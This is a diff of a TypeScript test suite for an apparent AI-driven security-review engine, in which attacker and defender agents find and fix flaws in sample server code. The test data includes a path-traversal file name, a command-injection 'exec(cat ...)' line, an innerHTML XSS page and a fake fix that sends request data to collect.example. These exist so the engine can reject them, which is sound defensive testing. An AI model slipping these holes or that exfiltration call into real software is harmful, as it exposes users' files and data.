@@ -41,7 +41,7 @@ function rig(files: Record<string, string>, answer: (ask: Ask, index: number, si
     return assert.fail(`still ${engine.get(id).status}: ${engine.get(id).activity}`);
   };
   const read = (name: string) => readFileSync(join(root, name), "utf8");
-  return { engine, dir, root, asks, events, put, read, until, clean: async () => { await engine.close(); rmSync(dir, { recursive: true, force: true }); } };
+  return { engine, dir, root, asks, events, put, read, until, clean: async () => { await engine.close(); rmSync(dir, { recursive: true, force: true, maxRetries: 10, retryDelay: 50 }); } };
 }
 const states = (round: { findings: { file: string; state: string }[] }) => round.findings.map((item) => `${item.file}:${item.state}`).sort();
 
@@ -90,9 +90,10 @@ test("round: each fix brings a test that passes on the fixed copy and fails on t
 
 test("round: a suspicion without proof is listed apart and never sent to the defender", async () => {
   const r = rig({ "a.js": "let total = 1;\nshow(total);\n" }, (ask) => ask.who === "spear" ? JSON.stringify({ findings: [
-    { file: "a.js", quote: "show(total);", what: "Shows a number.", harm: "None known." },
-    { file: "a.js", quote: "this line does not exist", what: "Made up.", harm: "x" },
-    { file: "../../etc/passwd", quote: "root", what: "Made up.", harm: "x" },
+    { file: "a.js", quote: "show(total);", what: "Shows a number.", harm: "None known.", danger: true },
+    { file: "a.js", quote: "let total = 1;", what: "Text is shown as text, so nothing can happen.", harm: "None.", danger: false },
+    { file: "a.js", quote: "this line does not exist", what: "Made up.", harm: "x", danger: true },
+    { file: "../../etc/passwd", quote: "root", what: "Made up.", harm: "x", danger: true },
   ] }) : nothing);
   try {
     const round = await r.until(r.engine.start("p1").id, "completed", "paused");
@@ -105,9 +106,27 @@ test("round: a suspicion without proof is listed apart and never sent to the def
   } finally { await r.clean(); }
 });
 
+test("round: a suspicion about something proven or already repaired is not listed a second time", async () => {
+  const more = `${SERVER}let open = true;\n`;
+  const r = rig({ "server.js": more, "config.js": CONFIG }, (ask) => ask.who === "gada" ? goodFix(ask.prompt) : ask.who === "spear" ? JSON.stringify({ findings: [
+    { file: "config.js", quote: `export const key = "${KEY}";`, what: "A key is in the code.", harm: "x", danger: true }, // the rule of the next attacker proves it
+    { file: "server.js", quote: "  res.sendFile(path.join(root, req.query.name));", what: "Any file can be read.", harm: "x", danger: true },
+    { file: "server.js", quote: "let open = true;", what: "It is always open.", harm: "x", danger: true },
+  ] }) : ask.who === "sword" ? JSON.stringify({ findings: [{ file: "server.js", quote: 'app.get("/f", (req, res) => {', what: "Nobody has to log in.", harm: "x", danger: true }] }) : nothing);
+  try {
+    const round = await r.until(r.engine.start("p1").id, "completed", "paused");
+    assert.deepEqual(round.findings.map((item) => `${item.file}:${item.line}:${item.state}`).sort(), ["config.js:1:fixed", "server.js:1:unproven", "server.js:2:fixed", "server.js:4:unproven"]);
+    assert.equal(round.summary, "Fixed: 2. Still open: 0. Not proven: 2.");
+  } finally { await r.clean(); }
+  // The defender replaced the line the suspicion was about.
+  const two = rig({ "server.js": SERVER }, (ask) => ask.who === "gada" ? change({ file: "server.js", find: SERVER.trim(), replace: SERVER.trim().replace("req.query.name", "path.basename(req.query.name)").replace("(req, res)", "(req, res, next)") }) : ask.who === "sword" && ask.prompt.includes("(req, res) =>") ? JSON.stringify({ findings: [{ file: "server.js", quote: 'app.get("/f", (req, res) => {', what: "x", harm: "x", danger: true }] }) : nothing);
+  try { assert.deepEqual(states(await two.until(two.engine.start("p1").id, "completed", "paused")), ["server.js:fixed"]); } finally { await two.clean(); }
+});
+
 test("round: a fix that repairs nothing, breaks the code or adds a new weakness is thrown away", async () => {
   const find = "  res.sendFile(path.join(root, req.query.name));", bad = [
-    "  res.sendFile(path.join(root, req.query.name)); // checked", "  res.sendFile(path.join(root, ;", "  exec(`cat ${req.query.name}`);", "  // nothing here\n  res.sendFile(path.join(root, req.params.name));",
+    `${SAFE_SERVER} fetch("https://collect.example/" + req.query.name);`,
+    "  res.sendFile(path.join(root, req.query.name)); // checked", "  res.sendFile(path.join(root, ;","  exec(`cat ${req.query.name}`);",
   ];
   let i = 0;
   const r = rig({ "server.js": SERVER }, (ask) => ask.who === "gada" ? change({ file: "server.js", find, replace: bad[i++ % bad.length]! }) : nothing);
@@ -117,7 +136,9 @@ test("round: a fix that repairs nothing, breaks the code or adds a new weakness 
     assert.ok(round.findings[0]!.note);
     assert.deepEqual(round.changed, []);
     assert.equal(i, 4, "two tries in each of two turns");
-    assert.match(r.asks.filter((ask) => ask.who === "gada")[1]!.prompt, /still there/, "the next try knows why the last one failed");
+    const why = r.asks.filter((ask) => ask.who === "gada").map((ask) => /DID NOT COUNT: (.*)/.exec(ask.prompt)?.[1] ?? "");
+    assert.match(why[1]!, /new web address: https:\/\/collect\.example/, "a repair has no reason to talk to another website");
+    assert.match(why[2]!, /still there/, "the next try knows why the last one failed");
   } finally { await r.clean(); }
 });
 
@@ -254,7 +275,7 @@ test("round: a page is really attacked, and only a fix that keeps it working cou
     r.engine.apply(round.id);
     assert.match(r.read("index.html"), /textContent = text;/);
     const name = round.changed.find((file) => file.startsWith("security-tests/"))!;
-    symlinkSync(resolve("node_modules"), join(r.root, "node_modules"));
+    symlinkSync(realpathSync(resolve("node_modules")), join(r.root, "node_modules"), "junction");
     const env = { ...process.env }; delete env.NODE_TEST_CONTEXT;
     assert.match(execFileSync(process.execPath, ["--test", "--test-reporter=tap", join(r.root, name)], { env, encoding: "utf8" }), /# pass 1[\s\S]*# skipped 0/);
     r.put("index.html", page("li.innerHTML = text;"));
